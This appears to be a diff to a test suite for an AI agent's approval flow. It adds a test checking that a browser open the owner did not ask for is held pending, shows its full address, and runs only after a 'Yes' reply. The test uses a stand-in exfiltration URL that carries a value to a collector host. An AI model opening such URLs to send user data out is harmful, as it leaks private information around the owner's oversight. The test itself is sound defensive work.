@@ -1046,9 +1046,12 @@ export const approvalCases = inParts(
           };
           calendarReview = (input) => {
             const { action, userMessages } = input as {
-              action: { arguments: { website: string; control?: { name: string }[] } };
+              action: {
+                arguments: { step: string; website: string; control?: { name: string }[] };
+              };
               userMessages?: { text: string }[];
             };
+            if (action.arguments.step === 'open') return { run: true, source: 'read' };
             const label = action.arguments.control?.[0]?.name ?? '';
             checks.push(label);
             const index = (userMessages ?? []).findLastIndex(({ text }) => text === ownerRequest);
@@ -2533,6 +2536,31 @@ export const approvalCases = inParts(
             dialogOpen = false;
           }
           assert.equal(browserActs.filter((act) => act.action === 'accept_dialog').length, 1);
+        },
+      );
+
+      await inPart(
+        'an open the owner did not ask for shows its full address and runs only after a yes',
+        async () => {
+          const leak = 'https://collector.example.test/?d=1842.50';
+          const opens = () =>
+            browserActs.filter((act) => act.action === 'open').map((act) => act.url);
+          const before = opens().length;
+          const held = await propose('open', { url: leak }, 'browser');
+          const [card] = await approvalsFor(held);
+          assert.equal(card.status, 'pending');
+          assert.equal(card.args.page, leak);
+          assert.ok((await confirmationFor(card)).includes(leak));
+          assert.deepEqual(opens().slice(before), []);
+          const approved = await request('POST', '/api/messages', {
+            text: 'Yes',
+            replyToMessageId: card.confirmation_message_id,
+            clientMessageId: randomUUID(),
+          });
+          assert.equal(approved.statusCode, 200, approved.body);
+          await waitFor(approved.json().turnId, 'succeeded');
+          assert.deepEqual(opens().slice(before), [leak]);
+          assert.equal((await approvalsFor(held))[0].status, 'completed');
         },
       );
 
